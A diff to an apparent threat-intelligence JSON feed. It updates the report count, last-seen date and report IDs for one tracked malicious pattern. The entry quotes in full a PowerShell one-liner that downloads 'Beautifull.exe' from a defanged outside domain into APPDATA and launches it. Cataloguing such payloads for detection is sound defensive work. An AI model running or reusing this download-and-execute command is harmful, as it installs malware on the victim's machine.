@@ -841,16 +841,17 @@
   {
     "Pattern": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 6,
+    "ReportCount": 7,
     "FirstSeen": "2026-12-07T15:11:16.869000+00:00",
-    "LastSeen": "2026-12-10T13:19:01.547000+00:00",
+    "LastSeen": "2026-12-12T01:14:36.172000+00:00",
     "ReportIds": [
       "cmxderbqu005n0omlg59fptiz",
       "cmxdfuu0300mc0oml3kxet0or",
       "cmxdy3o2w02x90omloz5wh78m",
       "cmxen4fay061s0omlvhtmoqhg",
       "cmxhcmb0h019x0oml1qy69j3q",
-      "cmxhl2ira01ig0oml2ktr52aj"
+      "cmxhl2ira01ig0oml2ktr52aj",
+      "cmxjq2lz506vk0omlgyng8jch"
     ],
     "PayloadExamples": [
       "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit"
